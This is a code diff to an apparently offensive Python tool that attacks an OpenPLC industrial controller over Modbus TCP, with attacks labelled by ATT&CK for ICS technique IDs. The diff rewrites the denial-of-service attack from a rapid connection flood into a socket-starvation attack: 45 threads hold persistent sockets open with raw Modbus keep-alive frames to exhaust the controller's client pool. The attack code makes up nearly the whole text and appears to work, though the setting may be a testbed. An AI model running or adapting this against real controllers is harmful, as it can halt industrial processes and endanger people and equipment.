@@ -28,7 +28,7 @@ HR_CMD_MODE = 1030        # Operating Mode (1 = Auto, 2 = Manual)
 attack_flags = {
     "1": False,  # Attack 1: Setpoint Tampering (T0836)
     "2": False,  # Attack 2: Telemetry Spoofing (T0856)
-    "3": False   # Attack 3: Traffic Flooding (T0814)
+    "3": False   # Attack 3: Socket Starvation DoS (T0814)
 }
 
 attack_status_msg = {
@@ -138,39 +138,47 @@ def attack_2(spoof_psi=120.0, num_workers=4):
     with state_lock:
         attack_status_msg["2"] = "Stopped"
 
-def _attack_3_flood_worker(worker_id):
+def _attack_3_socket_starvation_worker(worker_id):
     """Sub-worker thread for Attack 3 to exhaust sockets and flood queries continuously."""
     
-    RAW_MODBUS_READ_FRAME = b"\x00\x01\x00\x00\x00\x06\x01\x03\x00\x00\x00\x0a"
+    RAW_KEEPALIVE_FRAME = b"\x00\x01\x00\x00\x00\x06\x01\x03\x00\x00\x00\x0a"
+    client_sock = None
     while True:
         with state_lock:
             if not attack_flags["3"]:
                 break
         try:
-            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-            s.settimeout(1.0)
-            s.connect((PLC_HOST, PLC_PORT))
+            if client_sock is None:
+                client_sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                client_sock.settimeout(2.0)
+                client_sock.connect((PLC_HOST, PLC_PORT))
             
-            # Fire rapid raw frames without waiting to parse responses
-            for _ in range(50):
-                with state_lock:
-                    if not attack_flags["9"]:
-                        break
-                s.sendall(RAW_MODBUS_READ_FRAME)
-                time.sleep(0.001)
-                
-            time.sleep(0.02)
-            s.close()
+            # Send periodic keep-alive frame to hold socket active
+            client_sock.sendall(RAW_KEEPALIVE_FRAME)
+            time.sleep(1.0)
         except Exception:
-            time.sleep(0.1)
-
-def attack_3(num_workers=30):
-    """Attack 3: Modbus Socket Exhaustion & Connection Flood (DoS - T0814)."""
-    logging.info(f"[ATTACK-3 STARTED] Modbus Socket Exhaustion & Connection Flood ({num_workers} parallel threads)")
-    
+            if client_sock:
+                try:
+                    client_sock.close()
+                except Exception:
+                    pass
+            client_sock = None
+            time.sleep(0.2)
+    if client_sock:
+            try:
+                client_sock.close()
+            except Exception:
+                pass
+def attack_3(num_workers=45):
+    """
+    Exhausts OpenPLC's maximum client connection pool (MAX_CLIENTS)
+    by holding open persistent sockets without releasing them.
+    """
+    logging.info(f"[ATTACK-3 STARTED] Modbus TCP Socket Starvation ({num_workers} persistent held sockets)")
+        
     workers = []
     for wid in range(num_workers):
-        t = threading.Thread(target=_attack_3_flood_worker, args=(wid,), daemon=True)
+        t = threading.Thread(target=_attack_3_socket_starvation_worker, args=(wid,), daemon=True)
         t.start()
         workers.append(t)
 
@@ -178,7 +186,7 @@ def attack_3(num_workers=30):
         with state_lock:
             if not attack_flags["3"]:
                 break
-            attack_status_msg["3"] = f"ACTIVE (DoS Socket Exhaustion) - {num_workers} parallel flooding workers saturating port {PLC_PORT}"
+            attack_status_msg["3"] = f"ACTIVE (Socket Starvation DoS) - Exhausting OpenPLC port {PLC_PORT} with {num_workers} persistent sockets"
         time.sleep(0.5)
 
     for t in workers:
@@ -187,7 +195,6 @@ def attack_3(num_workers=30):
     logging.info("[ATTACK-3 TERMINATED]")
     with state_lock:
         attack_status_msg["3"] = "Stopped"
-
 
 # ----------------------------------------------------------------------------
 # Synchronous Flask Web Control UI (No Threading Needed)
